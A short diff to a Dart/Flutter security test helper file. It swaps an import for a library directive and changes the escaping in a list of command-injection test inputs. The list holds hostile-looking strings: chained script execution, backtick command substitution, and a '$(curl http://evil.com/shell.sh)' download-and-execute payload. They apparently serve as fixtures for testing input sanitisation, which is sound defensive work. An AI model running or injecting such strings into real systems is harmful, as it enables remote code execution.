@@ -1,7 +1,7 @@
 /// test/helpers/security_test_helpers.dart
 /// 
 /// Helper utilities for security testing
-import 'dart:io';
+library;
 import 'package:flutter_test/flutter_test.dart';
 
 class SecurityTestHelpers {
@@ -144,7 +144,7 @@ class SecurityTestHelpers {
       
       // Script execution
       'script.sh; ./malicious.sh',
-      'program.exe \`./payload.sh\`',
+      'program.exe `./payload.sh`',
       'program.exe \$(curl http://evil.com/shell.sh)',
       
       // Download and execute
